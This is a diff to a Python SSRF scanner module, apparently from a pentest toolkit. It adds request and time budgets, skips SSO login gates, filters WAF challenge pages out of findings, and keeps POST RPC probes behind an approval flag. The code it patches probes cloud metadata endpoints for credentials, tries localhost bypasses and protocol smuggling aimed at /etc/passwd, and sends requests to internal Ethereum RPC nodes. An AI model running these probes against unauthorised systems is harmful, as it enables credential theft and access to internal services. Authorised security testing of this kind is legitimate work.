@@ -15,6 +15,8 @@ import requests
 import re
 import sys
 import json
+import time
+import uuid
 from urllib.parse import urljoin, urlparse, quote
 from typing import List, Dict
 
@@ -92,26 +94,112 @@ SSRF_PARAMS = [
     "api", "api_url", "endpoint", "service", "backend",
 ]
 
+# Hosts/paths that mean "this URL is behind an SSO gate". Probing query
+# parameters on the gate is meaningless: every value redirects to the same
+# login page, which is how earlier runs burned their whole budget.
+AUTH_REDIRECT_MARKERS = (
+    "/realms/", "keycloak", "auth0", "okta.com",
+    "login.microsoftonline", "accounts.google.com",
+    "oauth2/authorize", "/oauth/authorize", "/sign_in", "/signin",
+)
+
+_DEADLINE = {"at": None}
+_MAX_REQUESTS = {"n": 0}
+_REQUEST_CAP = 140
+
+
+def _time_left():
+    at = _DEADLINE.get("at")
+    return None if at is None else max(0.0, at - time.time())
+
+
+def _budget_exhausted():
+    if _MAX_REQUESTS["n"] >= _REQUEST_CAP:
+        return True
+    left = _time_left()
+    return left is not None and left <= 0
+
+
+def _get(session, url, **kwargs):
+    _MAX_REQUESTS["n"] += 1
+    return session.get(url, verify=False, timeout=8,
+                       allow_redirects=False, **kwargs)
+
+
+def _redirects_to_auth(response):
+    if response.status_code not in (301, 302, 303, 307, 308):
+        return False
+    loc = (response.headers.get("Location") or "").lower()
+    return any(marker in loc for marker in AUTH_REDIRECT_MARKERS)
+
+
+def _response_signature(response):
+    body = response.content or b""
+    return (response.status_code,
+            response.headers.get("Location") or "",
+            (response.headers.get("Content-Type") or "").split(";")[0],
+            len(body),
+            hash(body))
+
+
+def param_is_live(base_url: str, param: str, session) -> bool:
+    """Return True only when the parameter actually changes the response.
+
+    A parameter that the app ignores produces byte-identical output for a
+    random token and for an absolute URL. Testing every metadata payload
+    against ignored parameters is what made the old module noisy and slow.
+    """
+    noise = f"n{uuid.uuid4().hex[:12]}"
+    probe = "https://example.com/ssrf-probe"
+    try:
+        baseline = _get(session, f"{base_url}?{param}={noise}")
+        candidate = _get(session, f"{base_url}?{param}={quote(probe)}")
+    except Exception:
+        return False
+    if _redirects_to_auth(baseline) or _redirects_to_auth(candidate):
+        return False
+    if baseline.status_code >= 400 and baseline.status_code == candidate.status_code:
+        return False
+    return _response_signature(baseline) != _response_signature(candidate)
+
+
 
 def test_ssrf_param(base_url: str, param: str, payload: str, session: requests.Session, label=""):
     """Test a single URL parameter for SSRF."""
+    if _budget_exhausted():
+        return False
     test_url = f"{base_url}?{param}={quote(payload)}"
     try:
-        r = session.get(test_url, verify=False, timeout=10, allow_redirects=True)
+        r = _get(session, test_url)
         body = r.text.lower()
+        content_type = (r.headers.get("Content-Type") or "").lower()
 
-        # Cloud metadata indicators (case-insensitive body match)
+        # WAF/challenge pages often echo the requested URL (and therefore the
+        # metadata hostname) back in their HTML. Never treat that as a leak.
+        challenge_markers = (
+            "just a moment", "cf-chl", "cloudflare", "attention required",
+            "captcha", "access denied", "request blocked",
+        )
+        if r.status_code in (403, 429, 503) or any(
+                marker in body for marker in challenge_markers):
+            return False
+
+        # Metadata responses are text/plain or JSON. HTML is a challenge page,
+        # an SPA shell, or the target's own error page, not metadata.
+        if not (200 <= r.status_code < 300) or "text/html" in content_type:
+            return False
+
+        # Strong metadata-only indicators. Do not use the request URL's own
+        # hostname (`metadata.google.internal`/`computeMetadata`) as evidence.
         indicators = [
-            "AccessKeyId", "SecretAccessKey", "Token:",
+            "AccessKeyId", "SecretAccessKey",
             "ami-id", "instance-id", "iam/security-credentials",
-            "computeMetadata", "serviceAccounts",
+            "project-id", "numeric-project-id", "service-accounts",
             "subscriptionId", "resourceGroupName",
-            "metadata.google.internal",
             '"code":"Success"', '"type":"AWS-HMAC"',
         ]
-        body_lower = body.lower()
         for ind in indicators:
-            if ind.lower() in body_lower:
+            if ind.lower() in body:
                 finding("CRITICAL", f"SSRF -> Cloud metadata leak via {param}",
                         test_url, payload,
                         f"Indicator '{ind}' found: {r.text[:300]}")
@@ -149,7 +237,10 @@ def probe_metadata_endpoints(base_url: str, params: List[str], session: requests
     """Probe all cloud metadata endpoints via identified SSRF params."""
     print(f"\033[1;35m[*] SSRF metadata probe on {base_url}\033[0m")
     for name, meta_url in METADATA_TARGETS.items():
-        for param in params:
+        for param in params[:4]:
+            if _budget_exhausted():
+                print("   [~] request/time budget reached — stopping metadata probe")
+                return
             if test_ssrf_param(base_url, param, meta_url, session, label=name):
                 break  # found one, move on
 
@@ -173,11 +264,12 @@ def probe_localhost_bypass(base_url: str, params: List[str], session: requests.S
         "redis_version", "memcached",
     ]
     for bypass in LOCALHOST_BYPASSES:
-        for param in params[:5]:
+        for param in params[:3]:
+            if _budget_exhausted():
+                return
             test_url = f"{base_url}?{param}={quote(bypass + '/admin')}"
             try:
-                r = session.get(test_url, verify=False, timeout=8,
-                                allow_redirects=False)
+                r = _get(session, test_url)
             except Exception:
                 continue
             if r.status_code != 200:
@@ -205,9 +297,11 @@ def test_protocol_smuggling(base_url: str, params: List[str], session: requests.
     ]
     for proto in protocols:
         for param in params[:3]:
+            if _budget_exhausted():
+                return
             test_url = f"{base_url}?{param}={quote(proto)}"
             try:
-                r = session.get(test_url, verify=False, timeout=8)
+                r = _get(session, test_url)
                 body = r.text
                 # Check for /etc/passwd content
                 if "root:" in body or "nobody:" in body:
@@ -238,7 +332,11 @@ def discover_ssrf_params(url: str, session: requests.Session) -> List[str]:
 
     # Add common SSRF params always
     found.extend(SSRF_PARAMS)
-    return list(set(found))
+    seen = []
+    for param in found:
+        if param and param not in seen:
+            seen.append(param)
+    return seen[:8]
 
 
 # ─────────────────────────────────────────────────────────
@@ -262,24 +360,35 @@ INTERNAL_RPC_TARGETS = [
     "http://10.0.0.1:8545",
 ]
 
-def test_defi_rpc_ssrf(base_url: str, params: List[str], session: requests.Session):
+def test_defi_rpc_ssrf(base_url: str, params: List[str], session: requests.Session,
+                       allow_state_change: bool = False):
     """Test for SSRF to internal Ethereum RPC nodes."""
     print(f"\033[1;35m[*] DeFi RPC SSRF probe on {base_url}\033[0m")
     for rpc_target in INTERNAL_RPC_TARGETS:
-        for param in params[:5]:
+        for param in params[:3]:
+            if _budget_exhausted():
+                return
             test_url = f"{base_url}?{param}={quote(rpc_target)}"
             try:
-                r = session.get(test_url, verify=False, timeout=8)
+                r = _get(session, test_url)
                 body = r.text
-                if '"jsonrpc"' in body or '"result"' in body or "eth_" in body:
+                ct = (r.headers.get("Content-Type") or "").lower()
+                if r.status_code == 200 and "text/html" not in ct and (
+                        '"jsonrpc"' in body or '"result"' in body
+                        or "eth_" in body):
                     finding("CRITICAL", "SSRF → Internal Ethereum RPC node exposed",
                             test_url, rpc_target, body[:300])
             except Exception:
                 pass
 
-    # Also test POST-based proxy params
+    # POST-based proxy probes are a state change. Only run them when the
+    # mission explicitly approves state_change; the module itself is `oob`.
+    if not allow_state_change:
+        return
     for rpc_payload in RPC_PAYLOADS[:2]:
         for target in INTERNAL_RPC_TARGETS:
+            if _budget_exhausted():
+                return
             try:
                 # Some apps take rpc_url in body
                 r = session.post(base_url, json={"rpc_url": target, "data": rpc_payload},
@@ -330,9 +439,11 @@ def test_blind_ssrf(base_url: str, params: List[str], oob_domain: str,
         token = oob.token("ssrf") if oob is not None else None
         target = oob.url(token) if oob is not None else payload
         for param in params:
+            if _budget_exhausted():
+                return
             test_url = f"{base_url}?{param}={quote(target)}"
             try:
-                session.get(test_url, verify=False, timeout=5)
+                _get(session, test_url)
                 print(f"   [>] Sent: {param}={target[:60]}")
             except Exception:
                 pass
@@ -351,10 +462,12 @@ def test_blind_ssrf(base_url: str, params: List[str], oob_domain: str,
 # Main runner
 # ─────────────────────────────────────────────────────────
 
-def run(targets: List[str], oob_domain: str = None, oob=None):
+def run(targets: List[str], oob_domain: str = None, oob=None,
+        module_timeout: int = 120, allow_state_change: bool = False):
     session = requests.Session()
     session.headers.update({"User-Agent": "Mozilla/5.0 (Pentest; RedTeam/1.0)"})
 
+    per_target = max(25.0, (float(module_timeout) * 0.8) / max(1, len(targets)))
     for target in targets:
         ok, reason = probe_reachable(session, target)
         if not ok:
@@ -362,13 +475,40 @@ def run(targets: List[str], oob_domain: str = None, oob=None):
             continue
 
         print(f"\n\033[1;35m[*] SSRF → {target}\033[0m")
+        _DEADLINE["at"] = time.time() + per_target
+        _MAX_REQUESTS["n"] = 0
+
+        # If the target itself is an SSO gate, query parameters cannot reach a
+        # backend fetch. Record the skip instead of spraying payloads at login.
+        try:
+            gate = _get(session, target)
+        except Exception:
+            gate = None
+        if gate is not None and _redirects_to_auth(gate):
+            print(f"   [-] {target} redirects to an SSO/login gate — "
+                  f"query-param SSRF not applicable")
+            continue
+
         params = discover_ssrf_params(target, session)
-        probe_metadata_endpoints(target, params, session)
-        probe_localhost_bypass(target, params, session)
-        test_protocol_smuggling(target, params, session)
-        test_defi_rpc_ssrf(target, params, session)
+        live = []
+        for param in params:
+            if _budget_exhausted():
+                break
+            if param_is_live(target, param, session):
+                live.append(param)
+        if not live:
+            print(f"   [-] no parameter changed the response "
+                  f"({len(params)} checked) — nothing to probe")
+            continue
+        print(f"   [*] live parameters: {', '.join(live)}")
+
+        probe_metadata_endpoints(target, live, session)
+        probe_localhost_bypass(target, live, session)
+        test_protocol_smuggling(target, live, session)
+        test_defi_rpc_ssrf(target, live, session,
+                           allow_state_change=allow_state_change)
         if oob_domain:
-            test_blind_ssrf(target, params, oob_domain, session, oob=oob)
+            test_blind_ssrf(target, live, oob_domain, session, oob=oob)
 
     return FINDINGS
 
